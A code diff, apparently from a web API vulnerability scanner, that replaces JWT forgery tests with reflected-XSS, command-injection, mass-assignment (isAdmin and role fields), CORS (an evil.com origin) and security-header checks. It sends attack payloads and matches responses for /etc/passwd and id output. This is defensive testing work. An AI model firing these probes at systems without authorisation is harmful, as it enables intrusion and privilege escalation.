             method: 'GET',
-            headers: testHeaders,
-            signal: AbortSignal.timeout(5000)
+            headers: {
+              'User-Agent': 'APISecurityScanner/2.0',
+              'Accept': 'text/html,application/json,*/*',
+              ...authHeaders
+            },
+            timeout: 5000
           });
+          requestsMade++;
+          const responseTime = Date.now() - start;
 
-          if (response.status === 200) {
-            findings.push({
-              id: this.generateId(),
-              title: 'JWT None Algorithm Accepted',
-              severity: 'critical',
-              category: 'jwt-security',
-              description: 'Server accepts JWT tokens with "none" algorithm, allowing token forgery',
-              evidence: 'Forged token with alg:none was accepted',
-              remediation: 'Reject tokens with "none" or empty algorithm. Validate algorithm explicitly.',
-              cve: 'CVE-2016-10555',
-              references: ['https://auth0.com/blog/critical-vulnerabilities-in-jwt-libraries/']
-            });
-          }
-        } catch {
-          // Test failed
-        }
-      }
-    } catch {
-      // Token parsing failed
-    }
+          // Check if payload is reflected unescaped in response
+          const escapedPayload = payload.replace(/[.*+?^${}()|[\]\\]/g, '\\$&');
+          
+          // Direct reflection check
+          const isReflected = new RegExp(escapedPayload, 'i').test(body);
+          
+          // Partial reflection checks for common XSS vectors
+          const partialReflection = 
+            body.includes('<script>') ||
+            body.includes('onerror=') ||
+            body.includes('onload=') ||
+            body.includes('javascript:') ||
+            body.includes('alert(');
 
-    // Test algorithm confusion (RS256 -> HS256)
-    if (analysis.algorithm?.startsWith('RS')) {
-      try {
-        const parts = authToken.split('.');
-        
-        // Change algorithm to HS256
-        const confusedHeader = { alg: 'HS256', typ: 'JWT' };
-        const confusedToken = [
-          Buffer.from(JSON.stringify(confusedHeader)).toString('base64url'),
-          parts[1],
-          Buffer.from('fake_signature').toString('base64url')
-        ].join('.');
-
-        const testHeaders = { ...headers, 'Authorization': `Bearer ${confusedToken}` };
-        const testUrl = `${baseUrl}/api/me` || `${baseUrl}/me`;
-        
-        try {
-          const response = await fetch(testUrl, {
-            method: 'GET',
-            headers: testHeaders,
-            signal: AbortSignal.timeout(5000)
-          });
-
-          // Some servers might accept this if they use public key as HMAC secret
-          if (response.status !== 401 && response.status !== 403) {
-            findings.push({
-              id: this.generateId(),
-              title: 'Potential JWT Algorithm Confusion',
+          if (isReflected || partialReflection) {
+            results.push({
+              vulnerabilityType: 'xss-reflected',
+              endpoint,
+              method: 'GET',
               severity: 'high',
-              category: 'jwt-security',
-              description: 'Server may be vulnerable to JWT algorithm confusion attack (RS256 -> HS256)',
-              evidence: 'Algorithm confusion test returned non-error status',
-              remediation: 'Explicitly verify the algorithm matches expected value. Reject mismatched algorithms.'
+              evidence: {
+                requestUrl: xssUrl,
+                requestHeaders: authHeaders,
+                responseStatus: response.status,
+                responseBody: body.substring(0, 500),
+                responseTime,
+                payload: payload.substring(0, 100),
+                reflectionType: isReflected ? 'full-reflection' : 'partial-reflection'
+              },
+              description: 'Cross-Site Scripting (XSS) vulnerability detected. User input is reflected in response without proper encoding/sanitization.',
+              remediation: 'Encode all output before rendering. Implement Content-Security-Policy headers. Validate and sanitize all user input using established libraries.',
+              owaspCategory: 'API08:2023 - Security Misconfiguration',
+              cvssScore: 7.5
             });
+            break; // One XSS finding per endpoint is sufficient
           }
-        } catch {
-          // Test failed
+
+          await delay(50);
+        } catch (error) {
+          // Request failed
         }
-      } catch {
-        // Token manipulation failed
       }
     }
 
-    return { findings };
-  }
+    // ================================================================
+    // Command Injection Tests
+    // ================================================================
+    console.log(`[Injection Test] Running command injection tests on ${endpoint}`);
 
-  /**
-   * Analyzes a JWT token
-   */
-  private analyzeToken(token: string): JwtAnalysisResult {
-    const issues: JwtAnalysisResult['issues'] = [];
-    
-    try {
-      const parts = token.split('.');
-      
-      if (parts.length !== 3) {
-        return {
-          token,
-          header: {},
-          payload: {},
-          issues: [{ severity: 'error', issue: 'Invalid format', description: 'Token does not have 3 parts' }],
-          isValid: false,
-          algorithm: 'unknown'
-        };
-      }
+    for (const payload of COMMAND_INJECTION_PAYLOADS.slice(0, 5)) {
+      if (requestsMade >= maxRequests) break;
 
-      // Decode header
-      const header = JSON.parse(Buffer.from(parts[0], 'base64url').toString());
-      const payload = JSON.parse(Buffer.from(parts[1], 'base64url').toString());
-      const algorithm = header.alg || 'unknown';
+      const cmdInjectUrl = `${baseEndpointUrl}?file=${encodeURIComponent(payload)}&path=${encodeURIComponent(payload)}&cmd=${encodeURIComponent(payload)}`;
 
-      // Check algorithm
-      if (algorithm === 'none' || algorithm === '' || algorithm === undefined) {
-        issues.push({
-          severity: 'critical',
-          issue: 'None Algorithm',
-          description: 'Token uses "none" algorithm which allows forgery'
+      try {
+        const start = Date.now();
+        const { response, body, responseTimeMs } = await makeHttpRequest(cmdInjectUrl, {
+          method: 'GET',
+          headers: {
+            'User-Agent': 'APISecurityScanner/2.0',
+            'Accept': 'text/plain,application/json,*/*',
+            ...authHeaders
+          },
+          timeout: 8000 // Longer timeout for command execution
         });
-      }
+        requestsMade++;
+        const responseTime = Date.now() - start;
 
-      if (algorithm === 'HS256' || algorithm === 'HS384' || algorithm === 'HS512') {
-        issues.push({
-          severity: 'info',
-          issue: 'HMAC Algorithm',
-          description: 'Token uses symmetric algorithm (HMAC). Ensure secret is properly secured.'
-        });
-      }
+        // Command injection indicators
+        const cmdPatterns = [
+          /root:.*:0:0/,           // /etc/passwd content
+          /bin\/bash/,
+          /bin\/sh/,
+          /uid=\d+.*gid=\d+/,      // whoami/id output
+          /total \d+/,             // ls output
+          /drwxr-xr-x/,            // ls -la output
+          /file.*\.txt/,           // cat file listing
+          /Documents|Downloads|Desktop/  // home directory listing
+        ];
 
-      if (algorithm.startsWith('RS') || algorithm.startsWith('ES') || algorithm.startsWith('PS')) {
-        issues.push({
-          severity: 'info',
-          issue: 'Asymmetric Algorithm',
-          description: 'Token uses asymmetric algorithm. Verify public key integrity.'
-        });
-      }
+        const isCommandInjected = cmdPatterns.some(p => p.test(body));
 
-      // Check expiry
-      if (payload.exp) {
-        const expDate = new Date(payload.exp * 1000);
-        if (expDate < new Date()) {
-          issues.push({
-            severity: 'medium',
-            issue: 'Token Expired',
-            description: `Token expired at ${expDate.toISOString()}`
-          });
-        }
-        
-        // Check for very long expiry
-        const daysUntilExpiry = (expDate.getTime() - Date.now()) / (1000 * 60 * 60 * 24);
-        if (daysUntilExpiry > 365) {
-          issues.push({
-            severity: 'medium',
-            issue: 'Long Expiry Time',
-            description: `Token valid for ${Math.round(daysUntilExpiry)} days. Consider shorter expiry.`
-          });
-        }
-      } else {
-        issues.push({
-          severity: 'high',
-          issue: 'No Expiry',
-          description: 'Token has no expiration claim (exp). Tokens should always expire.'
-        });
-      }
+        // Time-based detection for commands like sleep
+        const isTimeBased = responseTimeMs > 4000 && (payload.includes('sleep') || payload.includes('ping'));
 
-      // Check issued at
-      if (payload.iat) {
-        const iatDate = new Date(payload.iat * 1000);
-        const hoursSinceIssued = (Date.now() - iatDate.getTime()) / (1000 * 60 * 60);
-        
-        if (hoursSinceIssued < 0) {
-          issues.push({
-            severity: 'high',
-            issue: 'Token Issued in Future',
-            description: 'Token iat claim is in the future. Possible clock skew or forgery.'
-          });
-        }
-      }
-
-      // Check not before
-      if (payload.nbf) {
-        const nbfDate = new Date(payload.nbf * 1000);
-        if (nbfDate > new Date()) {
-          issues.push({
-            severity: 'info',
-            issue: 'Not Yet Valid',
-            description: `Token not valid until ${nbfDate.toISOString()}`
-          });
-        }
-      }
-
-      // Check audience
-      if (!payload.aud) {
-        issues.push({
-          severity: 'medium',
-          issue: 'No Audience',
-          description: 'Token has no audience claim (aud). Audience validation is recommended.'
-        });
-      }
-
-      // Check issuer
-      if (!payload.iss) {
-        issues.push({
-          severity: 'medium',
-          issue: 'No Issuer',
-          description: 'Token has no issuer claim (iss). Issuer validation is recommended.'
-        });
-      }
-
-      // Check for sensitive data in payload
-      const payloadStr = JSON.stringify(payload).toLowerCase();
-      const sensitivePatterns = [/password/, /secret/, /private_key/, /ssn/, /credit/i];
-      
-      for (const pattern of sensitivePatterns) {
-        if (pattern.test(payloadStr)) {
-          issues.push({
-            severity: 'high',
-            issue: 'Sensitive Data in Payload',
-            description: 'Token payload appears to contain sensitive information. Payloads are base64-encoded, not encrypted.'
+        if (isCommandInjected || isTimeBased) {
+          results.push({
+            vulnerabilityType: 'command-injection',
+            endpoint,
+            method: 'GET',
+            severity: 'critical',
+            evidence: {
+              requestUrl: cmdInjectUrl,
+              requestHeaders: authHeaders,
+              responseStatus: response.status,
+              responseBody: body.substring(0, 500),
+              responseTime,
+              payload: payload.substring(0, 50),
+              detectionType: isTimeBased ? 'time-based' : 'output-based'
+            },
+            description: 'Operating system command injection vulnerability detected. User input is passed to system shell without proper sanitization.',
+            remediation: 'Never pass user input directly to shell commands. Use safe APIs/libraries instead of system calls. Implement allowlists for acceptable input.',
+            owaspCategory: 'API08:2023 - Security Misconfiguration',
+            cvssScore: 10.0
           });
           break;
         }
-      }
 
-      // Check for role/privilege escalation vectors
-      if (payload.role === 'admin' || payload.isAdmin === true || payload.admin === true) {
-        issues.push({
-          severity: 'info',
-          issue: 'Admin Claims Present',
-          description: 'Token contains administrative privilege claims. Ensure these are validated server-side.'
-        });
+        await delay(50);
+      } catch (error) {
+        // Request failed
       }
-
-      return {
-        token,
-        header,
-        payload,
-        issues,
-        isValid: true,
-        algorithm,
-        expiresAt: payload.exp ? new Date(payload.exp * 1000) : undefined
-      };
-    } catch (error) {
-      return {
-        token,
-        header: {},
-        payload: {},
-        issues: [{
-          severity: 'error',
-          issue: 'Parse Error',
-          description: `Failed to parse token: ${(error as Error).message}`
-        }],
-        isValid: false,
-        algorithm: 'unknown'
-      };
     }
   }
 
-  // =========================================================================
-  // Utility Methods
-  // =========================================================================
+  console.log(`[Injection Test] Found ${results.length} injection vulnerabilities`);
+  return results;
+}
 
-  /**
-   * Gets JWT remediation recommendation
-   */
-  private getJwtRemediation(issue: string): string {
-    const remediations: Record<string, string> = {
-      'None Algorithm': 'Reject tokens with "none" algorithm. Always validate algorithm explicitly.',
-      'No Expiry': 'Add exp claim to all tokens. Use short-lived tokens (15-30 minutes for sessions).',
-      'Long Expiry Time': 'Reduce token lifetime. Use refresh tokens for long-lived sessions.',
-      'No Audience': 'Add aud claim and validate it on each request.',
-      'No Issuer': 'Add iss claim and validate it against expected issuer.',
-      'Token Expired': 'Implement proper token refresh mechanism.',
-      'Token Issued in Future': 'Check system clock synchronization. Validate iat claim.',
-      'Sensitive Data in Payload': 'Remove sensitive data from payload. Use reference IDs instead.',
-      'Admin Claims Present': 'Always validate privilege claims server-side, never trust client claims.'
-    };
-    
-    return remediations[issue] || 'Review JWT implementation against OWASP best practices.';
+// ============================================================================
+// Mass Assignment Testing Implementation
+// ============================================================================
+
+async function testMassAssignment(
+  baseUrl: string,
+  endpoints: string[],
+  authHeaders: Record<string, string>,
+  maxRequests: number = 20
+): Promise<APIScanResult[]> {
+  const results: APIScanResult[] = [];
+  const cleanBaseUrl = baseUrl.replace(/\/$/, '');
+  let requestsMade = 0;
+
+  const testEndpoints = endpoints.length > 0 ? endpoints : ['/api/users', '/api/profile', '/users', '/api/accounts'];
+
+  console.log(`[Mass Assignment Test] Testing ${testEndpoints.length} endpoints`);
+
+  for (const endpoint of testEndpoints) {
+    if (requestsMade >= maxRequests) break;
+
+    const testUrl = `${cleanBaseUrl}${endpoint}`;
+
+    for (const payload of MASS_ASSIGNMENT_PAYLOADS) {
+      if (requestsMade >= maxRequests) break;
+
+      // Test with PUT method (update)
+      try {
+        const start = Date.now();
+        const { response, body, responseTimeMs } = await makeHttpRequest(testUrl, {
+          method: 'PUT',
+          headers: {
+            'User-Agent': 'APISecurityScanner/2.0',
+            'Accept': 'application/json',
+            'Content-Type': 'application/json',
+            ...authHeaders
+          },
+          body: JSON.stringify(payload),
+          timeout: 5000
+        });
+        requestsMade++;
+        const responseTime = Date.now() - start;
+
+        // Check if mass assignment was successful
+        if ([200, 201, 204].includes(response.status)) {
+          const responseBody = body.toLowerCase();
+          
+          // Look for signs that privileged fields were accepted
+          const acceptedPrivilegedFields = [];
+          
+          if (responseBody.includes('admin')) acceptedPrivilegedFields.push('role/admin');
+          if (responseBody.includes('isadmin') || responseBody.includes('is_admin')) acceptedPrivilegedFields.push('isAdmin');
+          if (responseBody.includes('verified')) acceptedPrivilegedFields.push('verified');
+          if (responseBody.includes('credit') || responseBody.includes('balance')) acceptedPrivilegedFields.push('credits/balance');
+          if (responseBody.includes('permission')) acceptedPrivilegedFields.push('permissions');
+          if (responseBody.includes('superuser')) acceptedPrivilegedFields.push('superuser');
+          if (responseBody.includes('99999') || responseBody.includes('999999')) acceptedPrivilegedFields.push('manipulated-values');
+
+          if (acceptedPrivilegedFields.length > 0) {
+            results.push({
+              vulnerabilityType: 'mass-assignment',
+              endpoint,
+              method: 'PUT',
+              severity: acceptedPrivilegedFields.includes('role/admin') || acceptedPrivilegedFields.includes('isAdmin') ? 'critical' : 'high',
+              evidence: {
+                requestUrl: testUrl,
+                requestHeaders: { ...authHeaders, 'Content-Type': 'application/json' },
+                requestBody: JSON.stringify(payload),
+                responseStatus: response.status,
+                responseBody: body.substring(0, 500),
+                responseTime,
+                acceptedFields: acceptedPrivilegedFields
+              },
+              description: `Mass assignment vulnerability detected. API accepts arbitrary object properties including privileged fields: ${acceptedPrivilegedFields.join(', ')}`,
+              remediation: 'Use explicit allowlists for fields that can be set via API. Implement DTOs/schema validation. Reject unknown properties. Use libraries that support field filtering.',
+              owaspCategory: 'API03:2023 - Excessive Data Exposure',
+              cvssScore: acceptedPrivilegedFields.includes('role/admin') ? 8.5 : 7.0
+            });
+          }
+        }
+
+        await delay(50);
+      } catch (error) {
+        // PUT failed, try PATCH
+      }
+
+      if (requestsMade >= maxRequests) break;
+
+      // Test with PATCH method (partial update)
+      try {
+        const start = Date.now();
+        const { response, body, responseTimeMs } = await makeHttpRequest(testUrl, {
+          method: 'PATCH',
+          headers: {
+            'User-Agent': 'APISecurityScanner/2.0',
+            'Accept': 'application/json',
+            'Content-Type': 'application/json',
+            ...authHeaders
+          },
+          body: JSON.stringify(payload),
+          timeout: 5000
+        });
+        requestsMade++;
+        const responseTime = Date.now() - start;
+
+        if ([200, 201, 204].includes(response.status)) {
+          const responseBody = body.toLowerCase();
+          
+          if (responseBody.includes('admin') || responseBody.includes('isadmin') || 
+              responseBody.includes('verified') || responseBody.includes('credit')) {
+            // Avoid duplicate findings
+            if (!results.find(r => r.endpoint === endpoint && r.method === 'PATCH')) {
+              results.push({
+                vulnerabilityType: 'mass-assignment-patch',
+                endpoint,
+                method: 'PATCH',
+                severity: 'high',
+                evidence: {
+                  requestUrl: testUrl,
+                  requestHeaders: { ...authHeaders, 'Content-Type': 'application/json' },
+                  requestBody: JSON.stringify(payload),
+                  responseStatus: response.status,
+                  responseBody: body.substring(0, 500),
+                  responseTime
+                },
+                description: 'Mass assignment via PATCH detected. API accepts arbitrary properties in partial updates.',
+                remediation: 'Implement field-level authorization for PATCH operations. Use explicit allowlists.',
+                owaspCategory: 'API03:2023 - Excessive Data Exposure',
+                cvssScore: 7.0
+              });
+            }
+          }
+        }
+
+        await delay(50);
+      } catch (error) {
+        // PATCH failed
+      }
+
+      if (requestsMade >= maxRequests) break;
+
+      // Test with POST method (create)
+      try {
+        const postUrl = testUrl.endsWith('/') ? testUrl.slice(0, -1) : testUrl;
+        const start = Date.now();
+        const { response, body, responseTimeMs } = await makeHttpRequest(postUrl, {
+          method: 'POST',
+          headers: {
+            'User-Agent': 'APISecurityScanner/2.0',
+            'Accept': 'application/json',
+            'Content-Type': 'application/json',
+            ...authHeaders
+          },
+          body: JSON.stringify({
+            ...payload,
+            email: `test_${Date.now()}@test.com`, // Unique email to avoid conflicts
+            username: `testuser_${Date.now()}`
+          }),
+          timeout: 5000
+        });
+        requestsMade++;
+        const responseTime = Date.now() - start;
+
+        if ([200, 201].includes(response.status)) {
+          const responseBody = body.toLowerCase();
+          
+          if ((responseBody.includes('admin') || responseBody.includes('isadmin')) && 
+              !results.find(r => r.endpoint === endpoint && r.evidence.requestBody?.includes('isAdmin'))) {
+            results.push({
+              vulnerabilityType: 'mass-assignment-create',
+              endpoint,
+              method: 'POST',
+              severity: 'critical',
+              evidence: {
+                requestUrl: postUrl,
+                requestHeaders: { ...authHeaders, 'Content-Type': 'application/json' },
+                requestBody: JSON.stringify({ ...payload, email: '[REDACTED]', username: '[REDACTED]' }),
+                responseStatus: response.status,
+                responseBody: body.substring(0, 500),
+                responseTime
+              },
+              description: 'Critical mass assignment during resource creation! Admin privileges can be set when creating new resources.',
+              remediation: 'NEVER accept isAdmin, role, or privilege fields from user input during creation. Set these values server-side only based on business rules.',
+              owaspCategory: 'API03:2023 - Excessive Data Exposure',
+              cvssScore: 9.5
+            });
+          }
+        }
+
+        await delay(50);
+      } catch (error) {
+        // POST failed
+      }
+    }
   }
 
-  /**
-   * Gets CVE for JWT issue
-   */
-  private getJwtCve(issue: string): string | undefined {
-    const cves: Record<string, string> = {
-      'None Algorithm': 'CVE-2016-10555',
-      'Algorithm Confusion': 'CVE-2016-5431',
-      'No Expiry': 'N/A',
-      'Sensitive Data in Payload': 'N/A'
-    };
-    
-    return cves[issue];
+  console.log(`[Mass Assignment Test] Found ${results.length} mass assignment vulnerabilities`);
+  return results;
+}
+
+// ============================================================================
+// CORS Misconfiguration Testing Implementation
+// ============================================================================
+
+async function testCORS(targetUrl: string, maxRequests: number = 15): Promise<APIScanResult[]> {
+  const results: APIScanResult[] = [];
+  let requestsMade = 0;
+
+  console.log(`[CORS Test] Testing CORS configuration for: ${targetUrl}`);
+
+  const cleanUrl = targetUrl.replace(/\/$/, '');
+
+  for (const origin of CORS_TEST_ORIGINS) {
+    if (requestsMade >= maxRequests) break;
+
+    try {
+      const start = Date.now();
+      const controller = new AbortController();
+      const timeoutId = setTimeout(() => controller.abort(), 5000);
+      
+      const response = await fetch(cleanUrl, {
+        method: 'GET',
+        headers: {
+          'Origin': origin,
+          'Access-Control-Request-Method': 'GET',
+          'Access-Control-Request-Headers': 'authorization,content-type',
+          'User-Agent': 'APISecurityScanner/2.0'
+        },
+        signal: controller.signal
+      });
+      clearTimeout(timeoutId);
+      requestsMade++;
+      const responseTime = Date.now() - start;
+
+      const acao = response.headers.get('Access-Control-Allow-Origin');
+      const acac = response.headers.get('Access-Control-Allow-Credentials');
+      const acam = response.headers.get('Access-Control-Allow-Methods');
+      const acah = response.headers.get('Access-Control-Allow-Headers');
+
+      // VULNERABILITY: Reflects arbitrary origin
+      if (acao === origin) {
+        const severity = acac === 'true' ? 'medium' : 'low';
+        
+        results.push({
+          vulnerabilityType: 'cors-arbitrary-origin',
+          endpoint: cleanUrl,
+          method: 'GET',
+          severity,
+          evidence: {
+            requestUrl: cleanUrl,
+            requestHeaders: { Origin: origin },
+            responseStatus: response.status,
+            responseBody: '',
+            responseTime,
+            allowOrigin: acao,
+            allowCredentials: acac || 'not set',
+            allowMethods: acam || 'not set',
+            testedOrigin: origin
+          },
+          description: `CORS misconfiguration: Server reflects arbitrary Origin header value "${origin}". This allows any website to make cross-origin requests to this API.`,
+          remediation: 'Configure CORS to only allow trusted origins. Use an explicit allowlist instead of reflecting the Origin header.',
+          owaspCategory: 'API05:2023 - Broken Function Level Authorization',
+          cvssScore: acac === 'true' ? 6.5 : 4.0
+        });
+
+        // If credentials are allowed with arbitrary origin, it's more severe
+        if (acac === 'true') {
+          results.push({
+            vulnerabilityType: 'cors-credentials-arbitrary-origin',
+            endpoint: cleanUrl,
+            method: 'GET',
+            severity: 'medium',
+            evidence: {
+              requestUrl: cleanUrl,
+              requestHeaders: { Origin: origin },
+              responseStatus: response.status,
+              responseBody: '',
+              responseTime,
+              allowOrigin: acao,
+              allowCredentials: acac,
+              issue: 'Credentials allowed with arbitrary origin'
+            },
+            description: 'CRITICAL: CORS allows credentials (cookies, authorization headers) with arbitrary origins. This enables credential theft via cross-origin attacks.',
+            remediation: 'NEVER combine Access-Control-Allow-Credentials: true with wildcard or reflected origins. Use specific trusted origins only.',
+            owaspCategory: 'API05:2023 - Broken Function Level Authorization',
+            cvssScore: 7.5
+          });
+        }
+      }
+
+      // VULNERABILITY: Wildcard origin with credentials
+      if (acao === '*' && acac === 'true') {
+        results.push({
+          vulnerabilityType: 'cors-wildcard-with-credentials',
+          endpoint: cleanUrl,
+          method: 'GET',
+          severity: 'medium',
+          evidence: {
+            requestUrl: cleanUrl,
+            requestHeaders: { Origin: origin },
+            responseStatus: response.status,
+            responseBody: '',
+            responseTime,
+            allowOrigin: acao,
+            allowCredentials: acac
+          },
+          description: 'CORS configuration allows wildcard origin (*) with credentials. Browsers will block this, but it indicates misconfiguration.',
+          remediation: 'Remove Access-Control-Allow-Credentials: true when using wildcard origin, or specify exact allowed origins.',
+          owaspCategory: 'API05:2023 - Broken Function Level Authorization',
+          cvssScore: 4.0
+        });
+      }
+
+      // VULNERABILITY: Null origin allowed (useful for sandboxed content attacks)
+      if (acao === 'null') {
+        results.push({
+          vulnerabilityType: 'cors-null-origin',
+          endpoint: cleanUrl,
+          method: 'GET',
+          severity: 'low',
+          evidence: {
+            requestUrl: cleanUrl,
+            requestHeaders: { Origin: 'null' },
+            responseStatus: response.status,
+            responseBody: '',
+            responseTime,
+            allowOrigin: acao
+          },
+          description: 'CORS allows "null" origin. This can be exploited from sandboxed iframes or local files.',
+          remediation: 'Do not include "null" in your list of allowed origins unless specifically required.',
+          owaspCategory: 'API05:2023 - Broken Function Level Authorization',
+          cvssScore: 3.0
+        });
+      }
+
+      // INFO: Exposes too many methods
+      if (acam && ['PUT', 'DELETE', 'PATCH'].some(m => acam.toUpperCase().includes(m))) {
+        results.push({
+          vulnerabilityType: 'cors-permissive-methods',
+          endpoint: cleanUrl,
+          method: 'GET',
+          severity: 'info' as 'low',
+          evidence: {
+            requestUrl: cleanUrl,
+            requestHeaders: { Origin: origin },
+            responseStatus: response.status,
+            responseBody: '',
+            responseTime,
+            allowMethods: acam
+          },
+          description: `CORS exposes dangerous methods: ${acam}. Consider restricting to only necessary methods.`,
+          remediation: 'Limit Access-Control-Allow-Methods to only those actually needed (typically GET, POST, OPTIONS).',
+          owaspCategory: 'API05:2023 - Broken Function Level Authorization'
+        });
+      }
+
+      await delay(50);
+    } catch (error) {
+      console.log(`[CORS Test] Failed for origin ${origin}: ${error instanceof Error ? error.message : 'Unknown error'}`);
+    }
   }
 
-  /**
-   * Calculates total checks based on config
-   */
-  private calculateTotalChecks(config: ApiScanConfig): number {
-    let total = 0;
-    
-    if (config.scanTypes.includes('discovery') || config.scanTypes.length === 0) total += 5;
-    if (config.scanTypes.includes('rest')) total += 15;
-    if (config.scanTypes.includes('graphql')) total += 8;
-    if (config.scanTypes.includes('jwt')) total += 5;
-    
-    return total || 33; // Default if nothing specified
+  // Test preflight request handling
+  try {
+    if (requestsMade < maxRequests) {
+      const start = Date.now();
+      const controller = new AbortController();
+      const timeoutId = setTimeout(() => controller.abort(), 5000);
+      
+      const preflightResponse = await fetch(cleanUrl, {
+        method: 'OPTIONS',
+        headers: {
+          'Origin': 'https://evil.com',
+          'Access-Control-Request-Method': 'DELETE',
+          'Access-Control-Request-Headers': 'authorization,x-custom-header',
+          'User-Agent': 'APISecurityScanner/2.0'
+        },
+        signal: controller.signal
+      });
+      clearTimeout(timeoutId);
+      requestsMade++;
+      const responseTime = Date.now() - start;
+
+      const acao = preflightResponse.headers.get('Access-Control-Allow-Origin');
+      const acam = preflightResponse.headers.get('Access-Control-Allow-Methods');
+
+      if (acao === 'https://evil.com' && acam?.toUpperCase().includes('DELETE')) {
+        results.push({
+          vulnerabilityType: 'cors-preflight-dangerous-methods',
+          endpoint: cleanUrl,
+          method: 'OPTIONS',
+          severity: 'medium',
+          evidence: {
+            requestUrl: cleanUrl,
+            requestHeaders: { Origin: 'https://evil.com', 'Access-Control-Request-Method': 'DELETE' },
+            responseStatus: preflightResponse.status,
+            responseBody: '',
+            responseTime,
+            allowOrigin: acao,
+            allowMethods: acam
+          },
+          description: 'CORS preflight allows DELETE method from untrusted origin. This could allow cross-origin deletion of resources.',
+          remediation: 'Restrict which methods are allowed via CORS preflight. Do not allow destructive methods from untrusted origins.',
+          owaspCategory: 'API05:2023 - Broken Function Level Authorization',
+          cvssScore: 6.0
+        });
+      }
+    }
+  } catch (error) {
+    console.log('[CORS Test] Preflight test failed');
   }
 
-  /**
-   * Calculates summary statistics
-   */
-  private calculateSummary(findings: VulnerabilityFinding[]): ScanResult['summary'] {
-    return {
-      totalFindings: findings.length,
-      critical: findings.filter(f => f.severity === 'critical').length,
-      high: findings.filter(f => f.severity === 'high').length,
-      medium: findings.filter(f => f.severity === 'medium').length,
-      low: findings.filter(f => f.severity === 'low').length,
-      info: findings.filter(f => f.severity === 'info').length
-    };
-  }
+  console.log(`[CORS Test] Found ${results.length} CORS misconfigurations`);
+  return results;
+}
 
-  /**
-   * Generates unique ID
-   */
-  private generateId(): string {
-    return `find_${Date.now()}_${Math.random().toString(36).substring(2, 10)}`;
+// ============================================================================
+// Security Headers Analysis
+// ============================================================================
+
+async function analyzeSecurityHeaders(baseUrl: string): Promise<{ findings: APIScanResult[]; headers: Record<string, string> }> {
+  const findings: APIScanResult[] = [];
+  const cleanUrl = baseUrl.replace(/\/$/, '');
+
+  console.log(`[Security Headers] Analyzing headers for: ${baseUrl}`);
+
+  try {
+    const { response, body, responseTimeMs } = await makeHttpRequest(cleanUrl, {
+      method: 'GET',
+      headers: { 'User-Agent': 'APISecurityScanner/2.0' },
+      timeout: 10000
+    });
+
+    const headers: Record<string, string> = {};
+    response.headers.forEach((value, key) => {
+      headers[key] = value;
+    });
+
+    // Critical security headers to check
+    const securityHeaderChecks = [
+      { 
+        header: 'strict-transport-security', 
+        name: 'HSTS', 
+        severity: 'high' as const,
+        description: 'HTTP Strict Transport Security (HSTS) not enabled. Browser may fall back to insecure HTTP.',
+        remediation: 'Add Strict-Transport-Security header with max-age of at least 31536000 seconds (1 year) and includeSubDomains.'
+      },
+      { 
+        header: 'content-security-policy', 
+        name: 'CSP', 
+        severity: 'high' as const,
+        description: 'Content Security Policy (CSP) not configured. This increases risk of XSS attacks.',
+        remediation: 'Implement Content-Security-Policy header to restrict sources of executable scripts and other content.'
+      },
+      { 
+        header: 'x-content-type-options', 
+        name: 'X-Content-Type-Options', 
+        severity: 'medium' as const,
+        description: 'X-Content-Type-Options header missing. MIME sniffing may be enabled.',
+        remediation: 'Add X-Content-Type-Options: nosniff header to prevent MIME type sniffing.'
+      },
+      { 
+        header: 'x-frame-options', 
+        name: 'X-Frame-Options', 
+        severity: 'medium' as const,
+        description: 'X-Frame-Options header missing. Page may be vulnerable to clickjacking attacks.',
+        remediation: 'Add X-Frame-Options: DENY or SAMEORIGIN header to prevent clickjacking.'
+      },
+      { 
+        header: 'x-xss-protection', 
+        name: 'X-XSS-Protection', 
+        severity: 'low' as const,
+        description: 'X-XSS-Protection header not set. Legacy browser XSS filter may not be enabled.',
+        remediation: 'Consider adding X-XSS-Protection: 1; mode=block for legacy browser protection (note: modern browsers use CSP instead).'
+      },
+      { 
+        header: 'referrer-policy', 
+        name: 'Referrer-Policy', 
+        severity: 'low' as const,
+        description: 'Referrer-Policy header not set. Full URLs may be leaked in Referer header.',
+        remediation: 'Add Referrer-Policy header with appropriate value (strict-origin-when-cross-origin recommended).'
+      },
+      { 
+        header: 'permissions-policy', 
+        name: 'Permissions-Policy', 
+        severity: 'low' as const,
+        description: 'Permissions-Policy (formerly Feature-Policy) not configured. Browser features may be over-permissive.',
+        remediation: 'Add Permissions-Policy header to restrict browser features like camera, microphone, geolocation.'
+      },
+      { 
+        header: 'cache-control', 
+        name: 'Cache-Control (for sensitive)', 
+        severity: 'low' as const,
+        description: 'Cache-Control header may not properly restrict caching of sensitive data.',
+        remediation: 'Ensure Cache-Control: no-store, no-cache, must-revalidate for sensitive endpoints.',
+        conditional: () => {
+          const cc = headers['cache-control'] || '';
+          return !cc.includes('no-store') && response.status === 200;
+        }
+      }
+    ];
+
+    for (const check of securityHeaderChecks) {
+      const headerValue = headers[check.header];
+      const shouldReport = check.conditional ? check.conditional() : !headerValue;
+
+      if (shouldReport) {
+        findings.push({
+          vulnerabilityType: 'missing-security-header',
+          endpoint: cleanUrl,
+          method: 'GET',
+          severity: check.severity,
+          evidence: {
+            requestUrl: cleanUrl,
+            requestHeaders: {},
+            responseStatus: response.status,
+            responseBody: '',
+            responseTime: responseTimeMs,
+            missingHeader: check.header,
+            currentValue: headerValue || 'NOT SET'
+          },
+          description: check.description,
+          remediation: check.remediation,
+          owaspCategory: 'API08:2023 - Security Misconfiguration'
+        });
+      }
+    }
+
+    // Check for information disclosure in headers
+    const infoDisclosureHeaders = [
+      { header: 'server', pattern: /^$/ },
+      { header: 'x-powered-by', pattern: /^$/ },
+      { header: 'x-aspnet-version', pattern: /.*/ },
+      { header: 'x-runtime', pattern: /.*/ },
+      { header: 'x-version', pattern: /.*/ }
+    ];
+
+    for (const infoHeader of infoDisclosureHeaders) {
+      const value = headers[infoHeader.header];
+      if (value && value.trim() !== '') {
+        findings.push({
+          vulnerabilityType: 'information-disclosure-header',
+          endpoint: cleanUrl,
+          method: 'GET',
+          severity: 'low',
+          evidence: {
+            requestUrl: cleanUrl,
+            requestHeaders: {},
+            responseStatus: response.status,
+            responseBody: '',
+            responseTime: responseTimeMs,
+            disclosedHeader: infoHeader.header,
+            disclosedValue: value
+          },
+          description: `Server discloses technology information via ${infoHeader.header} header: ${value}`,
+          remediation: `Remove or sanitize the ${infoHeader.header} header to prevent technology fingerprinting.`,
+          owaspCategory: 'API07:2023 - Identification and Authentication Failures'
+        });
+      }
+    }
+
+    return { findings, headers };
+  } catch (error) {
